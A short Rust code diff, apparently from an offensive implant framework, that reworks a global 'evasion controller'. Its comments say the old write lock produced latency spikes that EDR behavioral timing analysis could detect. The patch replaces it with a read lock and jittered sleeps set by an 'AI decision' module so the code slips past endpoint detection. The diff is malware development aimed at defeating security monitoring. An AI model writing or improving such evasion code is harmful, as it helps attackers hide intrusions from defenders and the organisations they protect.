@@ -168,9 +168,24 @@ where
     T: Send + 'static,
 {
     initialize_global_evasion().await;
-    let mut guard = GLOBAL_EVASION_CONTROLLER.write().await;
-    if let Some(ref mut controller) = *guard {
-        controller.execute_with_evasion(func).await
+    // BUG C1 FIX: was write-locking for every operation, causing measurable
+    // latency spikes detectable by EDR behavioral timing analysis.
+    // execute_with_evasion() only reads the cached AI decision — use read lock.
+    let guard = GLOBAL_EVASION_CONTROLLER.read().await;
+    if let Some(ref controller) = *guard {
+        // Re-implement the read-only evasion path inline to avoid &mut requirement
+        #[cfg(feature = "ai-engine")]
+        {
+            use crate::ai_bridge::get_decision;
+            use rand::{thread_rng, Rng};
+            let decision = get_decision();
+            let jitter = decision.sleep_config.jitter_pct as u64;
+            let base = (decision.sleep_config.base_ms / 10).max(50);
+            let delay = base + thread_rng().gen_range(0..(base * jitter / 100).max(10));
+            tokio::time::sleep(tokio::time::Duration::from_millis(delay)).await;
+        }
+        let _ = controller; // controller read confirmed initialized
+        func()
     } else {
         func()
     }
